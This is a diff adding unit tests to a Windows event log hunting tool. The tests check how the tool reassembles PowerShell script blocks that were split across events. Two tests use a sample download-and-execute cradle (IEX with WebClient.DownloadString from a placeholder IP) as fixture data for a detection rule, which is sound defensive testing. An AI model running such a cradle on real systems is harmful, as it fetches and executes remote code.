@@ -180,6 +180,60 @@ class ReviewFixes(TempDir):
         self.assertTrue(stats[0].intact)
 
 
+PS = "Microsoft-Windows-PowerShell"
+PS_LOG = "Microsoft-Windows-PowerShell/Operational"
+
+
+def part(rid, num, total, text, block="{0f0f0f0f-1111-2222-3333-444444444444}", at=0):
+    return Ev(rid, T0 + timedelta(seconds=at), 4104, provider=PS, channel=PS_LOG,
+              data={"MessageNumber": num, "MessageTotal": total, "ScriptBlockText": text, "ScriptBlockId": block,
+                    "Path": ""})
+
+
+class ScriptBlockParts(TempDir):
+    """Synthetic 4104 events split the way PowerShell splits long script blocks."""
+
+    def test_a_cradle_cut_across_parts_is_found_once_joined(self):
+        path = self.write([part(1, 1, 2, "$x = 1; IEX (New-Object Net.WebC"),
+                           part(2, 2, 2, "lient).DownloadString('http://203.0.113.50/s.ps1')", at=1)],
+                          name="PowerShell.evtx")
+        findings, stats = hunt([path], load_builtin())
+        f = next(f for f in findings if f.rule_id == "ps-download-and-execute")
+        self.assertEqual(f.record_ids, [1, 2])
+        self.assertEqual(len(f.record_offsets), 2)
+        self.assertIn("reassembled from 2 parts", f.summary)
+        self.assertEqual(stats[0].incomplete_script_blocks, [])
+
+    def test_a_rule_that_fired_on_a_part_is_not_repeated_for_the_whole(self):
+        cradle = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/s.ps1')"
+        path = self.write([part(1, 1, 2, cradle), part(2, 2, 2, "Write-Output done", at=1)], name="PowerShell.evtx")
+        findings, _ = hunt([path], load_builtin())
+        hits_ = [f for f in findings if f.rule_id == "ps-download-and-execute"]
+        self.assertEqual([f.record_ids for f in hits_], [[1]])
+
+    def test_missing_parts_are_reported(self):
+        path = self.write([part(1, 1, 3, "a"), part(2, 3, 3, "c", at=1),
+                           part(3, 1, 2, "x", block="{b}", at=2), part(4, 2, 2, "y", block="{b}", at=3)],
+                          name="PowerShell.evtx")
+        findings, stats = hunt([path], load_builtin())
+        self.assertEqual(stats[0].incomplete_script_blocks, [{
+            "script_block_id": "{0f0f0f0f-1111-2222-3333-444444444444}", "computer": "WS01.corp.example",
+            "parts_read": [1, 3], "parts_total": 3, "record_ids": [1, 2], "too_large": False}])
+        f = next(f for f in findings if f.rule_id == "scriptblock-incomplete")
+        self.assertEqual((f.level, f.record_ids), ("low", [1, 2]))
+        self.assertTrue(stats[0].intact)                          # rollover is normal: a lead, not damage
+
+    def test_a_huge_block_is_not_joined(self):
+        import evtxhunter.hunter as h
+        old, h.MAX_BLOCK_CHARS = h.MAX_BLOCK_CHARS, 10
+        try:
+            path = self.write([part(1, 1, 2, "0123456789"), part(2, 2, 2, "abcdef", at=1)], name="PowerShell.evtx")
+            _, stats = hunt([path], load_builtin())
+        finally:
+            h.MAX_BLOCK_CHARS = old
+        self.assertEqual(stats[0].incomplete_script_blocks[0]["too_large"], True)
+
+
 class Damaged(TempDir):
     """A damaged log gives what can be read plus a named problem, never a silent clean result."""
 
